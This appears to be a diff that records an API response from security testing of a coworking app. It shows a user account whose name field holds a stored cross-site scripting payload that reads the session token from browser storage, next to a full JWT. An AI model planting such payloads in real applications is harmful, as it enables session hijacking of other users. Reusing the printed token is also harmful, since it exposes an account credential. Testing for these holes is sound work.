@@ -1,0 +1,2 @@
+{"token":"eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiI5NDRmZmVjZC00NTM5LTQ5M2ItOGJiNy00MWFlMjM5MDNlZGEiLCJyb2xlIjoidXNlciIsImlhdCI6MTc5Nzc2OTM0MywiZXhwIjoxNzk3NzcyOTQzfQ.oWVv0N-X348pvtAsScWxKhrAmF9CW9xdhlXL8NPtv_I","user":{"id":"944ffecd-4539-493b-8bb7-41ae23903eda","email":"xss@cowork.ma","name":"<img src=x onerror=\"alert('JWT: ' + localStorage.getItem('cowork_token'))\">","role":"user"}}
+HTTP 200
